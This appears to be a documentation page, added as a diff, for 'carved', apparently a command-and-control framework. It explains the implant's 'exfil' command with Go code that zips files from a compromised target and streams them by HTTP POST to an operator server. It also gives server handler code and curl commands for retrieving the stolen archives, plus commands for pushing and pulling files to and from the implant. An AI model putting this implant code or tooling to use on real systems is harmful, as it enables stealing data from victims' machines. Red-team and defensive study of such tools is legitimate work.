@@ -1,0 +1,117 @@
+---
+title: "File exfiltration with carved"
+description: "Use the exfil command to zip and stream files or directories from a target to the carved server, then download them from the web panel or API."
+---
+
+carved's `exfil` command zips a file or directory in memory on the implant and streams it directly to the server without writing a zip file to disk. Exfiltrated files are stored on the server and accessible via the web panel or API.
+
+## The exfil command
+
+```
+exfil <path>
+```
+
+`<path>` can be either a file path or a directory path. Both are handled by the same `StreamZip` function in `implant/pkg/modules/exfil/exfil.go`.
+
+### How it works
+
+The implant uses an `io.Pipe` to zip and stream data simultaneously — no intermediate file is written anywhere:
+
+```go
+// exfil/exfil.go
+func PostExfil(serverURL string, targetPath string, filename string, userAgent string, implantID string) error {
+    pr, pw := io.Pipe()
+
+    go func() {
+        err := StreamZip(targetPath, pw)
+        pw.CloseWithError(err)
+    }()
+
+    return httpPost(url, pr, filename, userAgent, implantID)
+}
+```
+
+`StreamZip` walks the path and writes each entry into a `zip.Writer` using `zip.Deflate` compression, streaming directly into the pipe writer. The pipe reader is handed to the HTTP client, so bytes flow from disk → zip compressor → network in a single pass.
+
+The HTTP POST uses the following headers:
+
+| Header | Value |
+|--------|-------|
+| `Content-Type` | `application/zip` |
+| `X-Filename` | `exfil_<task-id[:8]>.zip` |
+| `X-Implant-ID` | implant UUID |
+
+### Server-side storage
+
+The server's `/exfil` handler (`listeners/http.go`) streams the request body directly to disk using `io.Copy`:
+
+```go
+// listeners/http.go — handleExfil
+uploadDir := filepath.Join("uploads", "exfil")
+os.MkdirAll(uploadDir, 0755)
+written, err := io.Copy(saveFile, r.Body)
+```
+
+Files are saved to `uploads/exfil/<filename>` on the server. The filename comes from the `X-Filename` request header; if absent, the server falls back to `exfil_<unix-nano>.zip`.
+
+## Retrieving exfiltrated files
+
+<Tabs>
+  <Tab title="Web panel">
+    Navigate to the **Exfil** tab in the sidebar. The table lists all files in `uploads/exfil/` with filename, size, and modification timestamp.
+
+    Click the download button next to any entry to fetch the zip archive directly from the server.
+  </Tab>
+  <Tab title="API">
+    **List exfil files**
+    ```bash
+    curl http://YOUR_IP:9000/api/exfil \
+      -b "session=TOKEN"
+    ```
+
+    Response:
+    ```json
+    {
+      "success": true,
+      "data": [
+        {
+          "name": "exfil_a1b2c3d4.zip",
+          "size": 204800,
+          "created": "2025-01-15T10:30:00Z"
+        }
+      ]
+    }
+    ```
+
+    **Download a file**
+    ```bash
+    curl http://YOUR_IP:9000/api/exfil/exfil_a1b2c3d4.zip \
+      -b "session=TOKEN" \
+      -o exfil_a1b2c3d4.zip
+    ```
+  </Tab>
+</Tabs>
+
+## File upload and download (operator ↔ implant)
+
+`exfil` moves data from the **implant to the server**. carved also supports moving files in the other direction via separate commands:
+
+### upload — operator machine → implant
+
+```
+upload <local-file> <remote-path>
+```
+
+The operator selects a file in the web panel UI. The file content is sent as the task's `data` payload, and the implant writes it to the specified remote path. The file never touches the C2 listener's upload directory.
+
+### download — implant → server
+
+```
+download <remote-path>
+```
+
+The implant reads the file and returns the raw bytes as task output. The result is base64-encoded in the API response. In the web panel, a **save** button appears on the completed task to download the binary locally via the browser.
+
+<Note>
+`download` stores the file content as task output in the SQLite database. For large files, prefer `exfil` — it streams to disk on the server without loading the entire file into memory or the database.
+</Note>
